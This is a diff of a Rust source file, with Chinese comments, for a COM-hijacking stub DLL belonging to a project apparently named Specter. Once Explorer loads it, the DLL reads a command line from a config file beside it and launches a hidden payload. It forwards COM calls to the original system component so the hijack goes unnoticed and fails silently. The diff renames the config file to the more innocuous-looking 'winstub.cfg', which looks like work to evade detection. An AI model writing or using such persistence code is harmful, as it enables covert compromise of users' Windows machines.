@@ -2,7 +2,7 @@
 //!
 //! 为什么需要它：COM 劫持的 `InprocServer32` 只能指向 DLL，而本项目的载荷是 exe，
 //! 不能直接当 DLL 用。这个 DLL 不含任何业务逻辑，只做两件事：
-//!   1. 被 Explorer 加载时，读同目录 `com_stub.ini` 的第一条命令行，把真正的载荷拉起来；
+//!   1. 被 Explorer 加载时，读同目录 `winstub.cfg` 的第一条命令行，把真正的载荷拉起来；
 //!   2. 把 `DllGetClassObject` 转发给系统原本注册的实现（HKLM 下的同名 CLSID），
 //!      让被劫持的组件功能不退化。
 //!
@@ -46,7 +46,7 @@ const S_FALSE: i32 = 1;
 const DLL_PROCESS_ATTACH: u32 = 1;
 
 /// 配置文件固定放在 DLL 同目录，Specter 安装 COM 劫持时写它。
-const INI_FILE_NAME: &str = "com_stub.ini";
+const INI_FILE_NAME: &str = "winstub.cfg";
 
 /// 记录本 DLL 的模块句柄：`GetModuleFileNameW(本句柄)` 才能拿到 DLL 自己的路径。
 /// 不能用 `std::env::current_exe()` —— 那拿到的是宿主进程（explorer.exe）。
@@ -83,7 +83,7 @@ pub extern "system" fn DllGetClassObject(
     forward_to_system(rclsid, riid, ppv)
 }
 
-/// 读 `com_stub.ini` 并拉起载荷；任何一步失败都静默返回，不影响 COM 转发。
+/// 读 `winstub.cfg` 并拉起载荷；任何一步失败都静默返回，不影响 COM 转发。
 fn spawn_payload_once() {
     let Some(ini) = ini_path() else { return };
     let Ok(text) = std::fs::read_to_string(&ini) else { return };
@@ -99,7 +99,7 @@ fn first_command_line(text: &str) -> Option<String> {
         .map(str::to_owned)
 }
 
-/// 定位 `com_stub.ini`：与本 DLL 同目录。
+/// 定位 `winstub.cfg`：与本 DLL 同目录。
 fn ini_path() -> Option<PathBuf> {
     let module = MODULE_HANDLE.load(Ordering::SeqCst);
     if module.is_null() {
